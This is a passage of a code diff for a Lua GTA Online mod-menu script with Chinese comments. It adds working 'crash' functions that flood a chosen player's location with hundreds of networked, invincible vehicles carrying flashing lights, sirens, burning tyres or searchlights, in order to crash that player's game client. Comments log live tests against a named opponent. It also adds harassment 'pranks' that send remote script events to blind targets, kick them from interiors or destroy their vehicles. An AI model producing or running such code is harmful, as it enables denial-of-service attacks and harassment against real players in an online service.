+                                    if type(pin) == "number" and pin ~= 0 and ENTITY.DOES_ENTITY_EXIST(pin) then
+                                        pcall(function() PED.SET_PED_INTO_VEHICLE(pin, 0, -1) end)
+                                    end
+                                end
+                            end
+                            pcall(function() ENTITY.FREEZE_ENTITY_POSITION(v, false) end)
+                            crashDeleteEntity(v)
+                        end
+                    end)
+                end
+                if i % 8 == 0 then Script.Yield(1) end
+            end
+            Script.Yield(500)
+        end
+    end
+
+    ------------------------------------------------------------------ 22.5 通用载具生成（多通道回退 + 车辆池诊断）
+    -- 2026-12-25 实测复盘（Cherax.log）：
+    --   12:55:32 车灯崩溃 90 辆全成；12:56:08 车灯V2 只出 92 辆后 SpawnVehicle 开始返回 0；
+    --   12:56:59 目标 ipishi- 反打，塞 126 次 ruiner2 创建被本机 Spam Protection 拦截；
+    --   13:00 探照灯 0/60、警灯 0/130、胎烟 0/220 全 0 —— 车辆池被上一轮残留 + 反打占满，新建全部失败。
+    -- 对策：① 数量按池剩余空间收敛（FX_MAX_VEH + 池余量）；② 生成失败走 5 通道回退并带错误回显；
+    --       ③ 失败文案带上 车辆池 cur/max 与最后一次底层返回，便于定位是池满还是被拦。
+    local FX_MAX_VEH = 120
+
+    local function fxPoolStat(kind)
+        local cur, mx = 0, 0
+        pcall(function()
+            if PoolMgr then
+                local f = PoolMgr["GetCurrent" .. kind .. "Count"]
+                if type(f) == "function" then cur = f() or 0 end
+                local m = PoolMgr["GetMax" .. kind .. "Count"]
+                if type(m) == "function" then mx = m() or 0 end
+            end
+        end)
+        if type(cur) ~= "number" or cur < 0 then cur = 0 end
+        if type(mx) ~= "number" or mx < 0 then mx = 0 end
+        return math.floor(cur), math.floor(mx)
+    end
+
+    local function fxVehAlive(v)
+        if type(v) ~= "number" or v == 0 then return false end
+        local e = false
+        pcall(function() e = ENTITY.DOES_ENTITY_EXIST(v) == true end)
+        return e
+    end
+
+    -- 清池回收（2026-12-25 13:10 实测）：Cherax 报 车辆池 138/300 但 138 之后 SpawnVehicle 与
+    -- 原生 CREATE_VEHICLE 全部返回 0 —— GTA 载具池真实可用槽位约 138。崩溃残留 + 对手反打
+    -- 把槽位占死，脚本重载后 CrashTrack 已清空，旧实体永远删不掉，只能按池扫描回收。
+    -- 保留：所有在线玩家 Ped（含本机）、玩家所在载具；其余（残留车 / 对手刷的车 / NPC）全删。
+    local FX_REAL_VEH_CAP = 138
+
+    local function fxGuardTables()
+        local peds, vehs = {}, {}
+        pcall(function()
+            local lped = PLAYER.PLAYER_PED_ID() or 0
+            if type(lped) == "number" and lped ~= 0 then peds[lped] = true end
+        end)
+        pcall(function()
+            for i = 0, 255 do
+                local p = PLAYER.GET_PLAYER_PED_SCRIPT_INDEX(i) or 0
+                if type(p) == "number" and p ~= 0 and ENTITY.DOES_ENTITY_EXIST(p) == true then
+                    peds[p] = true
+                    local inV = false
+                    pcall(function() inV = PED.IS_PED_IN_ANY_VEHICLE(p, false) == true end)
+                    if inV then
+                        local v = 0
+                        pcall(function() v = PED.GET_VEHICLE_PED_IS_IN(p, false) or 0 end)
+                        if type(v) == "number" and v ~= 0 then vehs[v] = true end
+                    end
+                end
+            end
+        end)
+        return peds, vehs
+    end
+
+    -- 本块（1288 起的 do）拿不到 104-1242 块里的 local poolGet，这里内置同款句柄获取
+    local function fxPoolGet(kind, i)
+        if not PoolMgr then return 0 end
+        local fn = PoolMgr["GetC" .. kind] or PoolMgr["Get" .. kind]
+        if type(fn) ~= "function" then return 0 end
+        local raw = nil
+        pcall(function() raw = fn(i) end)
+        if raw == nil then return 0 end
+        local h = raw
+        if type(h) ~= "number" then
+            h = 0
+            pcall(function()
+                if _G.GTA and GTA.PointerToHandle and raw ~= 0 then
+                    h = GTA.PointerToHandle(raw) or 0
+                end
+            end)
+        end
+        if type(h) ~= "number" or h == 0 then return 0 end
+        return h
+    end
+
+    local function fxWipePool(kind, guard, capN)
+        local cur, mx = fxPoolStat(kind)
+        local scan = mx > 0 and mx or 300
+        local freed = 0
+        for i = 0, scan - 1 do
+            if capN and freed >= capN then break end
+            local h = fxPoolGet(kind, i)
+            if type(h) == "number" and h ~= 0 and (not guard or not guard[h]) then
+                local ex = false
+                pcall(function() ex = ENTITY.DOES_ENTITY_EXIST(h) == true end)
+                if ex then
+                    pcall(function()
+                        ENTITY.SET_ENTITY_AS_MISSION_ENTITY(h, true, true)
+                        ENTITY.DELETE_ENTITY(h)
+                    end)
+                    pcall(function() ENTITY.SET_ENTITY_AS_NO_LONGER_NEEDED(h) end)
+                    freed = freed + 1
+                end
+            end
+            if i % 32 == 0 then pcall(Script.Yield, 1) end
+        end
+        return freed
+    end
+
+    local function fxReclaimAll()
+        local before, mx = fxPoolStat("Vehicle")
+        local peds, vehs = fxGuardTables()
+        local freedV = fxWipePool("Vehicle", vehs)
+        local after = (fxPoolStat("Vehicle"))
+        local freedP = 0
+        if after > 0 or freedV == 0 then
+            freedP = fxWipePool("Ped", peds)
+        end
+        return before, after, mx, freedV, freedP
+    end
+
+    -- 五通道回退：SpawnVehicle(hash, autoCleanup=true/false) → SpawnVehicle(模型名) → 原生 CREATE_VEHICLE
+    local function fxSpawnVehicle(hash, name, x, y, z, heading)
+        local last = "nil"
+        local function try(label, fn)
+            local ok, v = pcall(fn)
+            if ok then
+                if type(v) == "number" and v ~= 0 and fxVehAlive(v) then return v, label end
+                last = label .. " ret=" .. tostring(v)
+            else
+                last = label .. " err=" .. tostring(v)
+            end
+            return 0, nil
+        end
+        local v, how = try("sv1", function() return GTA.SpawnVehicle(hash, x, y, z, heading, true, true) end)
+        if v ~= 0 then return v, how, nil end
+        v, how = try("sv2", function() return GTA.SpawnVehicle(hash, x, y, z, heading, true, false) end)
+        if v ~= 0 then return v, how, nil end
+        if type(name) == "string" and name ~= "" then
+            v, how = try("sv3", function() return GTA.SpawnVehicle(name, x, y, z, heading, true, true) end)
+            if v ~= 0 then return v, how, nil end
+            v, how = try("sv4", function() return GTA.SpawnVehicle(name, x, y, z, heading, true, false) end)
+            if v ~= 0 then return v, how, nil end
+        end
+        v, how = try("native", function() return VEHICLE.CREATE_VEHICLE(hash, x, y, z, heading, true, true, false) end)
+        if v ~= 0 then return v, how, nil end
+        -- 五通道全 0：可能是生成途中槽位又被占满（残留/反打），当场再回收一轮后重试
+        fxReclaimAll()
+        v, how = try("sv1b", function() return GTA.SpawnVehicle(hash, x, y, z, heading, true, false) end)
+        if v ~= 0 then return v, how, nil end
+        v, how = try("native2", function() return VEHICLE.CREATE_VEHICLE(hash, x, y, z, heading, true, true, false) end)
+        if v ~= 0 then return v, how, nil end
+        return 0, nil, last
+    end
+
+    local function fxClampCount(count, curNow, capLimit)
+        if type(count) ~= "number" or count < 1 then count = 1 end
+        local cur = curNow
+        if type(cur) ~= "number" then cur = (fxPoolStat("Vehicle")) end
+        local room = (capLimit or FX_REAL_VEH_CAP) - cur - 6
+        if room < 6 then room = 6 end
+        local cap = capLimit or FX_MAX_VEH
+        if room < cap then cap = room end
+        if count > cap then count = cap end
+        return count, cur, FX_REAL_VEH_CAP
+    end
+
+    local function carlightRun(pid, vehHash, modelKey, label, count, gapMs, full)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        local ped = getTargetPedHandle(pid)
+        if ped == 0 then return false, "目标无效" end
+        if type(vehHash) ~= "number" or vehHash == 0 then return false, "哈希失败" end
+        ensureSafeDistance(pid, 400, "车灯崩溃")
+        if not loadModelSafe(vehHash, 150) then return false, "模型加载失败" end
+        local cx, cy, cz = pos.x, pos.y, pos.z
+        local heading = 0.0
+        pcall(function()
+            local off = ENTITY.GET_OFFSET_FROM_ENTITY_IN_WORLD_COORDS(ped, 0.0, 3.0, 0.0)
+            if off and type(off.x) == "number" and type(off.y) == "number" and type(off.z) == "number" then
+                cx, cy, cz = off.x, off.y, off.z
+            end
+            heading = (ENTITY.GET_ENTITY_HEADING(ped) or 0.0) + 180.0
+        end)
+        local vehs, peds = {}, {}
+        local made, lastErr = 0, nil
+        local before, after, pmx, freedV, freedP = fxReclaimAll()
+        local want, poolCur, poolMax = fxClampCount(count, after)
+        for i = 1, want do
+            local p = 0
+            pcall(function() p = PED.CREATE_RANDOM_PED(cx, cy, cz) or 0 end)
+            if type(p) == "number" and p ~= 0 then
+                peds[#peds + 1] = p
+                trackAdd(p)
+            end
+            local veh, how, serr = fxSpawnVehicle(vehHash, modelKey, cx, cy, cz, heading)
+            if veh == 0 then
+                veh, how, serr = fxSpawnVehicle(vehHash, modelKey,
+                    pos.x + (math.random() - 0.5) * 2.0,
+                    pos.y + (math.random() - 0.5) * 2.0,
+                    pos.z + 0.5, math.random(0, 360) + 0.0)
+            end
+            if veh ~= 0 then
+                made = made + 1
+                vehs[#vehs + 1] = veh
+                trackAdd(veh)
+                pcall(function() ENTITY.SET_ENTITY_AS_MISSION_ENTITY(veh, true, true) end)
+                forceNet(veh, "veh", pid)
+                if p ~= 0 then forceNet(p, "ped", pid) end
+                pcall(function()
+                    ENTITY.SET_ENTITY_COLLISION(veh, false, true)
+                    ENTITY.FREEZE_ENTITY_POSITION(veh, true)
+                    if p ~= 0 then
+                        ENTITY.SET_ENTITY_INVINCIBLE(p, true)
+                        PED.SET_PED_INTO_VEHICLE(p, veh, -1)
+                    end
+                    ENTITY.SET_ENTITY_INVINCIBLE(veh, true)
+                    VEHICLE.SET_VEHICLE_ENGINE_ON(veh, true, true, false)
+                    for m = 0, 3 do VEHICLE.SET_VEHICLE_NEON_ENABLED(veh, m, true) end
+                    VEHICLE.SET_VEHICLE_LIGHTS(veh, 3)
+                    if full then
+                        if p ~= 0 then PED.SET_BLOCKING_OF_NON_TEMPORARY_EVENTS(p, true) end
+                        VEHICLE.SET_VEHICLE_KEEP_ENGINE_ON_WHEN_ABANDONED(veh, true)
+                        VEHICLE.SET_AMBIENT_VEHICLE_NEON_ENABLED(veh, true)
+                        for n = 17, 22 do VEHICLE.TOGGLE_VEHICLE_MOD(veh, n, true) end
+                        VEHICLE.SET_VEHICLE_XENON_LIGHT_COLOR_INDEX(veh, 10)
+                        VEHICLE.SET_VEHICLE_HEADLIGHT_SHADOWS(veh, 3)
+                        VEHICLE.SET_VEHICLE_INTERIORLIGHT(veh, true)
+                        VEHICLE.SET_VEHICLE_FORCE_INTERIORLIGHT(veh, true)
+                    end
+                end)
+            else
+                lastErr = serr
+            end
+            Script.Yield(gapMs)
+        end
+        unloadModel(vehHash)
+        if made == 0 then
+            return false, "载具生成失败(车辆池 " .. tostring(before) .. "→" .. tostring(after) .. "/" .. tostring(pmx)
+                .. " · 回收 " .. tostring(freedV) .. "车/" .. tostring(freedP) .. "ped · "
+                .. tostring(lastErr or "无返回") .. ")"
+        end
+        Script.Yield(15000)
+        carlightCleanup(peds, vehs, full)
+        return true, tostring(label) .. " " .. tostring(made) .. " 辆(池 " .. tostring(before) .. "→" .. tostring(after) .. ")"
+    end
+
+    local function crashCarLight(pid)
+        return carlightRun(pid, J("deluxo", 0), "deluxo", "德罗索", 90, 120, false)
+    end
+
+    local function crashCarLightV2(pid)
+        return carlightRun(pid, J("ruiner2", 0), "ruiner2", "Ruiner2", 300, 80, true)
+    end
+
+    ------------------------------------------------------------------ 23. 同类渲染压迫崩溃（警灯爆闪 / 胎烟焚烧 / 霓虹频闪 / 探照灯）
+    local function fxSpawnPack(pid, vehHash, modelKey, count, gapMs, zOff, setup, capLimit)
+        local pos = getTargetPos(pid)
+        if not pos then return nil, nil, 0, "目标无效" end
+        local ped = getTargetPedHandle(pid)
+        if ped == 0 then return nil, nil, 0, "目标无效" end
+        if type(vehHash) ~= "number" or vehHash == 0 then return nil, nil, 0, "哈希失败" end
+        ensureSafeDistance(pid, 400, "渲染压迫")
+        if not loadModelSafe(vehHash, 150) then return nil, nil, 0, "模型加载失败" end
+        local cx, cy, cz = pos.x, pos.y, pos.z
+        local heading = 0.0
+        pcall(function()
+            local off = ENTITY.GET_OFFSET_FROM_ENTITY_IN_WORLD_COORDS(ped, 0.0, 3.0, 0.0)
+            if off and type(off.x) == "number" and type(off.y) == "number" and type(off.z) == "number" then
+                cx, cy, cz = off.x, off.y, off.z
+            end
+            heading = (ENTITY.GET_ENTITY_HEADING(ped) or 0.0) + 180.0
+        end)
+        if type(zOff) == "number" and zOff ~= 0 then cz = cz + zOff end
+        local vehs, peds = {}, {}
+        local made, lastErr = 0, nil
+        local before, after, pmx, freedV, freedP = fxReclaimAll()
+        local want, poolCur, poolMax = fxClampCount(count, after, capLimit)
+        for i = 1, want do
+            local p = 0
+            pcall(function() p = PED.CREATE_RANDOM_PED(cx, cy, cz) or 0 end)
+            if type(p) == "number" and p ~= 0 then
+                peds[#peds + 1] = p
+                trackAdd(p)
+            end
+            local veh, how, serr = fxSpawnVehicle(vehHash, modelKey, cx, cy, cz, heading)
+            if veh == 0 then
+                veh, how, serr = fxSpawnVehicle(vehHash, modelKey,
+                    pos.x + (math.random() - 0.5) * 2.0,
+                    pos.y + (math.random() - 0.5) * 2.0,
+                    pos.z + 0.5, math.random(0, 360) + 0.0)
+            end
+            if veh ~= 0 then
+                made = made + 1
+                vehs[#vehs + 1] = veh
+                trackAdd(veh)
+                pcall(function() ENTITY.SET_ENTITY_AS_MISSION_ENTITY(veh, true, true) end)
+                forceNet(veh, "veh", pid)
+                if p ~= 0 then forceNet(p, "ped", pid) end
+                pcall(function()
+                    ENTITY.SET_ENTITY_COLLISION(veh, false, true)
+                    ENTITY.FREEZE_ENTITY_POSITION(veh, true)
+                    if p ~= 0 then
+                        ENTITY.SET_ENTITY_INVINCIBLE(p, true)
+                        PED.SET_PED_INTO_VEHICLE(p, veh, -1)
+                    end
+                    ENTITY.SET_ENTITY_INVINCIBLE(veh, true)
+                    VEHICLE.SET_VEHICLE_ENGINE_ON(veh, true, true, false)
+                end)
+                if setup then pcall(function() setup(veh, p, i) end) end
+            else
+                lastErr = serr
+            end
+            Script.Yield(gapMs)
+        end
+        unloadModel(vehHash)
+        if made == 0 then
+            return nil, nil, 0, "载具生成失败(车辆池 " .. tostring(before) .. "→" .. tostring(after) .. "/" .. tostring(pmx)
+                .. " · 回收 " .. tostring(freedV) .. "车/" .. tostring(freedP) .. "ped · "
+                .. tostring(lastErr or "无返回") .. ")"
+        end
+        return vehs, peds, made, nil, want, before, after, pmx
+    end
+
+    -- 1) 警灯爆闪：警车全车灯 + 警灯频闪（siren / 大灯 / 霓虹每 50ms 整体翻转）
+    local function fxSirenSetup(veh)
+        pcall(function() VEHICLE.SET_VEHICLE_SIREN(veh, true) end)
+        pcall(function() VEHICLE.SET_VEHICLE_HAS_MUTED_SIRENS(veh, true) end)
+        pcall(function() VEHICLE.SET_VEHICLE_KEEP_ENGINE_ON_WHEN_ABANDONED(veh, true) end)
+        for m = 0, 3 do pcall(function() VEHICLE.SET_VEHICLE_NEON_ENABLED(veh, m, true) end) end
+        pcall(function() VEHICLE.SET_VEHICLE_XENON_LIGHT_COLOR_INDEX(veh, 10) end)
+        for n = 17, 22 do pcall(function() VEHICLE.TOGGLE_VEHICLE_MOD(veh, n, true) end) end
+        pcall(function() VEHICLE.SET_VEHICLE_LIGHTS(veh, 3) end)
+        pcall(function() VEHICLE.SET_VEHICLE_HEADLIGHT_SHADOWS(veh, 3) end)
+        pcall(function() VEHICLE.SET_VEHICLE_INTERIORLIGHT(veh, true) end)
+        pcall(function() VEHICLE.SET_VEHICLE_FORCE_INTERIORLIGHT(veh, true) end)
+    end
+
+    local function crashSirenCrash(pid)
+        local vehs, peds, made, err, want, pb, pc, pm = fxSpawnPack(pid, J("police", 0), "police", 130, 70, 0, fxSirenSetup)
+        if not vehs then return false, err or "警灯车生成失败" end
+        for round = 1, 120 do
+            local on = (round % 2 == 0)
+            for i = 1, #vehs do
+                local v = vehs[i]
+                if v and v ~= 0 then
+                    pcall(function() VEHICLE.SET_VEHICLE_SIREN(v, on) end)
+                    pcall(function() VEHICLE.SET_VEHICLE_LIGHTS(v, on and 3 or 0) end)
+                    pcall(function() VEHICLE.SET_VEHICLE_NEON_ENABLED(v, 0, on) end)
+                    pcall(function() VEHICLE.SET_VEHICLE_NEON_ENABLED(v, 1, on) end)
+                    pcall(function() VEHICLE.SET_VEHICLE_NEON_ENABLED(v, 2, on) end)
+                    pcall(function() VEHICLE.SET_VEHICLE_NEON_ENABLED(v, 3, on) end)
+                end
+            end
+            Script.Yield(50)
+        end
+        Script.Yield(15000)
+        carlightCleanup(peds, vehs, true)
+        return true, "警灯爆闪 " .. tostring(made) .. "/" .. tostring(want) .. " 辆(池 " .. tostring(pb) .. "→" .. tostring(pc) .. ")"
+    end
+
+    -- 2) 胎烟焚烧：全部车轮爆胎（持续胎烟）+ 引擎自燃（火光 + 浓烟）
+    local function fxTyreSetup(veh)
+        for wheel = 0, 7 do
+            pcall(function() VEHICLE.SET_VEHICLE_TYRE_BURST(veh, wheel, true, 1000.0) end)
+        end
+        pcall(function() VEHICLE.SET_VEHICLE_TYRE_SMOKE_COLOR(veh, 255, 255, 255) end)
+        pcall(function() VEHICLE.SET_VEHICLE_ENGINE_HEALTH(veh, -4000.0) end)
+        pcall(function() VEHICLE.SET_VEHICLE_BODY_HEALTH(veh, 900.0) end)
+        pcall(function() VEHICLE.SET_VEHICLE_KEEP_ENGINE_ON_WHEN_ABANDONED(veh, true) end)
+    end
+
+    local function crashTyreCrash(pid)
+        local vehs, peds, made, err, want, pb, pc, pm = fxSpawnPack(pid, J("ruiner2", 0), "ruiner2", 220, 45, 0, fxTyreSetup)
+        if not vehs then return false, err or "焚烧车生成失败" end
+        Script.Yield(18000)
+        carlightCleanup(peds, vehs, true)
+        return true, "胎烟焚烧 " .. tostring(made) .. "/" .. tostring(want) .. " 辆(池 " .. tostring(pb) .. "→" .. tostring(pc) .. ")"
+    end
+
+    -- 3) 霓虹频闪：全车灯开满后每 50ms 整体切换 大灯 / 霓虹 / 车内灯 开关
+    local function fxFlickerSetup(veh)
+        for m = 0, 3 do pcall(function() VEHICLE.SET_VEHICLE_NEON_ENABLED(veh, m, true) end) end
+        pcall(function() VEHICLE.SET_VEHICLE_XENON_LIGHT_COLOR_INDEX(veh, 10) end)
+        for n = 17, 22 do pcall(function() VEHICLE.TOGGLE_VEHICLE_MOD(veh, n, true) end) end
+        pcall(function() VEHICLE.SET_VEHICLE_LIGHTS(veh, 3) end)
+        pcall(function() VEHICLE.SET_VEHICLE_HEADLIGHT_SHADOWS(veh, 3) end)
+        pcall(function() VEHICLE.SET_VEHICLE_INTERIORLIGHT(veh, true) end)
+        pcall(function() VEHICLE.SET_VEHICLE_FORCE_INTERIORLIGHT(veh, true) end)
+    end
+
+    local function crashFlicker(pid)
+        local vehs, peds, made, err, want, pb, pc, pm = fxSpawnPack(pid, J("zentorno", 0), "zentorno", 120, 60, 0, fxFlickerSetup)
+        if not vehs then return false, err or "频闪车生成失败" end
+        for round = 1, 110 do
+            local on = (round % 2 == 0)
+            for i = 1, #vehs do
+                local v = vehs[i]
+                if v and v ~= 0 then
+                    pcall(function() VEHICLE.SET_VEHICLE_LIGHTS(v, on and 3 or 0) end)
+                    pcall(function()
+                        for m = 0, 3 do VEHICLE.SET_VEHICLE_NEON_ENABLED(v, m, on) end
+                    end)
+                    pcall(function() VEHICLE.SET_VEHICLE_INTERIORLIGHT(v, on) end)
+                end
+            end
+            Script.Yield(50)
+        end
+        Script.Yield(12000)
+        carlightCleanup(peds, vehs, true)
+        return true, "霓虹频闪 " .. tostring(made) .. "/" .. tostring(want) .. " 辆(池 " .. tostring(pb) .. "→" .. tostring(pc) .. ")"
+    end
+
+    -- 4) 探照灯：警用直升机悬停目标上方，全部开启 searchlight + 满速旋翼
+    local function fxSearchSetup(veh)
+        pcall(function() VEHICLE.SET_VEHICLE_ENGINE_ON(veh, true, true, true) end)
+        pcall(function() VEHICLE.SET_HELI_BLADES_FULL_SPEED(veh) end)
+        pcall(function() VEHICLE.SET_VEHICLE_SEARCHLIGHT(veh, true, true) end)
+        pcall(function() VEHICLE.SET_VEHICLE_LIGHTS(veh, 3) end)
+        pcall(function() VEHICLE.SET_VEHICLE_NEON_ENABLED(veh, 0, true) end)
+    end
+
+    local function crashSearchLight(pid)
+        local vehs, peds, made, err, want, pb, pc, pm = fxSpawnPack(pid, J("polmav", 0), "polmav", 150, 90, 18.0, fxSearchSetup, 144)
+        if not vehs then return false, err or "探照灯生成失败" end
+        Script.Yield(18000)
+        carlightCleanup(peds, vehs, true)
+        return true, "探照灯 " .. tostring(made) .. "/" .. tostring(want) .. " 架(池 " .. tostring(pb) .. "→" .. tostring(pc) .. ")"
+    end
+
     Crash.handlers = {
         invalidped = function(pid) return crashInvalidPedCrash(pid) end,
         parachute = function(pid) return crashParachute(pid) end,
@@ -3551,28 +3061,13 @@ do
         holyv1 = function(pid) return crashHolyV1(pid) end,
         holyv2 = function(pid) return crashHolyV2(pid) end,
         poolcrash = function(pid) return crashPoolCrash(pid) end,
-        paraveh = function(pid) return crash7Paraveh(pid) end,
-        paraped = function(pid) return crash7Paraped(pid) end,
-        paraobj = function(pid) return crash7Paraobj(pid) end,
-        hijackveh = function(pid) return crash7Hijackveh(pid) end,
-        pintoggle = function(pid) return crash7Pintoggle(pid) end,
-        pinpool = function(pid) return crash7Pinpool(pid) end,
-        attachloop = function(pid) return crash7Attachloop(pid) end,
-        attachdeep = function(pid) return crash7Attachdeep(pid) end,
-        attachfan = function(pid) return crash7Attachfan(pid) end,
-        attachped = function(pid) return crash7Attachped(pid) end,
-        coordstack = function(pid) return crash7Coordstack(pid) end,
-        scalezero = function(pid) return crash7Scalezero(pid) end,
-        physmass = function(pid) return crash7Physmass(pid) end,
-        angwild = function(pid) return crash7Angwild(pid) end,
-        quatnull = function(pid) return crash7Quatnull(pid) end,
-        slowdrip = function(pid) return crash7Slowdrip(pid) end,
-        jitterstack = function(pid) return crash7Jitterstack(pid) end,
-        typechurn = function(pid) return crash7Typechurn(pid) end,
-        legitmix = function(pid) return crash7Legitmix(pid) end,
-        splitowner = function(pid) return crash7Splitowner(pid) end,
         sesustain = function(pid) return crashSeSustain(pid) end,
-        ptfx = function(pid) return crash7Ptfx(pid) end,
+        carlight = function(pid) return crashCarLight(pid) end,
+        carlight2 = function(pid) return crashCarLightV2(pid) end,
+        sirencrash = function(pid) return crashSirenCrash(pid) end,
+        tyrecrash = function(pid) return crashTyreCrash(pid) end,
+        flicker = function(pid) return crashFlicker(pid) end,
+        searchlight = function(pid) return crashSearchLight(pid) end,
     }
 end
 
@@ -3594,7 +3089,13 @@ Crash.prank = {
         { id = "aimblock", label = "无法瞄准我" },
         { id = "noise", label = "震巨大噪音" },
         { id = "sms", label = "疯狂垃圾短信" },
+        { id = "smszh", label = "疯狂垃圾短信（中文）" },
+        { id = "flash", label = "闪光弹" },
         { id = "banknote", label = "假账通知" },
+        { id = "errand", label = "奇怪的差事" },
+        { id = "ceoraid", label = "假公司突袭" },
+        { id = "interior", label = "踹出室内" },
+        { id = "killcar", label = "强制销毁个人载具" },
     },
     labels = {},
     handlers = {},
@@ -3603,8 +3104,10 @@ Crash.prank = {
     tagObjs = {},     -- [pid] = { ped = 目标ped句柄, objs = { {handle=实体, part=部件配置}, ... } }
     aimBlock = {},    -- [pid] = true 已对目标开启「无法瞄准我」
     noiseActive = {}, -- [pid] = true 正在对目标循环叠加网络爆炸声（只响不炸）
-    smsActive = {},   -- [pid] = true 正在对目标循环发手机垃圾短信
-    smsIdx = {},      -- [pid] = 下一条要发的短信索引
+    smsActive = {},   -- [pid] = true 正在对目标循环发手机垃圾短信（英文）
+    smsIdx = {},      -- [pid] = 下一条要发的英文短信索引
+    smsZhActive = {}, -- [pid] = true 正在对目标循环发手机垃圾短信（中文）
+    smsZhIdx = {},    -- [pid] = 下一条要发的中文短信索引
     bankActive = {},  -- [pid] = true 正在对目标循环推送假账通知
     bankIdx = {},     -- [pid] = 下一条要推的假账通知索引
 }
@@ -4202,6 +3705,129 @@ do
         return true
     end)
 
+    -- 闪光弹：点击一次在目标所在位置引爆一枚联网闪光弹爆炸（EXP_TAG_FLASHGRENADE），一次性不常驻——
+    -- 与震巨大噪音同用 GTA.AddExplosion(CExplosionArgs)：NoDamage=true 不伤血、NoFx=false 保留闪光视觉、
+    -- MakeSound=true 有爆响、IsLocalOnly=false 联网同步；目标客户端自己的游戏收到闪光弹爆炸事件后
+    -- 会触发本地白屏致盲（屏幕特效只能由目标本机触发，不能直接改别人屏幕）
+    local function prankFlash(pid)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        if pid == prankLocalPlayerId() and not Prank.selfOk then return false, "不能对自己使用" end
+        if not headtagNativesReady() then return false, "natives 未加载" end
+        local pos = noiseTargetPos(pid)
+        if not pos then return false, "目标位置无效" end
+        local tag = eExplosionTag.EXP_TAG_FLASHGRENADE
+        if tag == nil then return false, "闪光弹爆炸类型不可用" end
+        local ok, res = pcall(function()
+            local args = CExplosionArgs.New(tag, V3.New(pos.x, pos.y, pos.z))
+            if not args then return false end
+            args.NoDamage = true
+            args.NoFx = false
+            args.MakeSound = true
+            args.IsLocalOnly = false
+            return GTA.AddExplosion(args) ~= false
+        end)
+        if not ok or not res then
+            logErr("闪光弹触发失败 → pid=" .. tostring(pid) .. "：" .. tostring(ok and "AddExplosion 返回 false" or res))
+            return false, "闪光弹触发失败"
+        end
+        return true, "已投掷闪光弹：对方屏幕致盲数秒"
+    end
+
+    Prank.handlers.flash = prankFlash
+    Prank.flash = prankFlash
+
+    -- v1.49.0 脚本事件恶搞四件套（一次性卡片，无常驻状态）：全部走与假账通知/披萨相同的
+    -- GTA.TriggerScriptEvent 通道（槽位 hash / sender / 0 / 载荷…，bits = 1 << pid）；
+    -- 事件哈希取自 YimMenu eRemoteEvent，载荷除 START_ACTIVITY 外统一填 0（参数格式游戏内未实测，
+    -- 若被目标端防护拦截或无效，只需调整对应载荷）
+    local SE_CEORAID_HASH = -1906536929       -- TriggerCEORaid：假公司突袭
+    local SE_KICK_INTERIOR_HASH = -1496371358 -- KickFromInterior：把目标踹出当前室内
+    local SE_DESTROY_PV_HASH = 109434679      -- DestroyPersonalVehicle：销毁目标个人载具
+    local PRANK_EVENT_ROUNDS = 3
+    local PRANK_EVENT_GAP_MS = 120
+
+    local function prankRemoteEvent(hash, pid, extra)
+        local myId = prankLocalPlayerId()
+        if myId < 0 then return false end
+        local args = { hash, myId, 0, 0, 0 }
+        if type(extra) == "table" then
+            for i = 1, #extra do args[3 + i] = extra[i] end
+        end
+        local bits = 1 << pid
+        for round = 1, PRANK_EVENT_ROUNDS do
+            local ok = pcall(function() GTA.TriggerScriptEvent(bits, args) end)
+            if not ok and round == 1 then return false end
+            if round < PRANK_EVENT_ROUNDS then pcall(Script.Yield, PRANK_EVENT_GAP_MS) end
+        end
+        return true
+    end
+
+    -- 奇怪的差事：随机派发一个奇葩差事（START_ACTIVITY 1450115979）。活动 ID 只从安全池挑：
+    -- 340 披萨配送（已实测有效）、11 高尔夫、13 靶场（枚举值，效果待实测）；
+    -- 绝不使用 12（网球）——YimMenu 把 StartActivity 12 当崩溃向量处理，会崩目标客户端
+    local ERRAND_ACTIVITIES = {
+        { id = 340, name = "披萨配送" },
+        { id = 11,  name = "高尔夫" },
+        { id = 13,  name = "靶场" },
+    }
+    local ERRAND_EXTRA_ARG = -1
+    local ERRAND_SEND_ROUNDS = 2
+    local ERRAND_SEND_GAP_MS = 150
+
+    local function prankErrand(pid, pick)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        local myId = prankLocalPlayerId()
+        if myId < 0 then return false, "本地玩家ID无效" end
+        if pid == myId and not Prank.selfOk then return false, "不能对自己使用" end
+        local total = #ERRAND_ACTIVITIES
+        local idx = tonumber(pick)
+        if type(idx) ~= "number" or idx < 1 or idx > total or idx ~= math.floor(idx) then
+            idx = math.random(1, total)
+        end
+        local act = ERRAND_ACTIVITIES[idx]
+        local bits = 1 << pid
+        local args = { SE_START_ACTIVITY_HASH, myId, 0, act.id, ERRAND_EXTRA_ARG }
+        for round = 1, ERRAND_SEND_ROUNDS do
+            local ok = pcall(function() GTA.TriggerScriptEvent(bits, args) end)
+            if not ok and round == 1 then return false, "事件发送失败" end
+            if round < ERRAND_SEND_ROUNDS then pcall(Script.Yield, ERRAND_SEND_GAP_MS) end
+        end
+        return true, "已派发奇怪差事：" .. act.name .. "（活动 " .. tostring(act.id) .. "）"
+    end
+
+    Prank.handlers.errand = prankErrand
+    Prank.errand = prankErrand
+
+    local function prankCeoRaid(pid)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        if pid == prankLocalPlayerId() and not Prank.selfOk then return false, "不能对自己使用" end
+        if not prankRemoteEvent(SE_CEORAID_HASH, pid) then return false, "事件发送失败" end
+        return true, "已给目标安排假公司突袭"
+    end
+
+    Prank.handlers.ceoraid = prankCeoRaid
+    Prank.ceoraid = prankCeoRaid
+
+    local function prankKickInterior(pid)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        if pid == prankLocalPlayerId() and not Prank.selfOk then return false, "不能对自己使用" end
+        if not prankRemoteEvent(SE_KICK_INTERIOR_HASH, pid) then return false, "事件发送失败" end
+        return true, "已尝试把目标踹出室内"
+    end
+
+    Prank.handlers.interior = prankKickInterior
+    Prank.interior = prankKickInterior
+
+    local function prankKillCar(pid)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        if pid == prankLocalPlayerId() and not Prank.selfOk then return false, "不能对自己使用" end
+        if not prankRemoteEvent(SE_DESTROY_PV_HASH, pid) then return false, "事件发送失败" end
+        return true, "已尝试销毁目标的个人载具"
+    end
+
+    Prank.handlers.killcar = prankKillCar
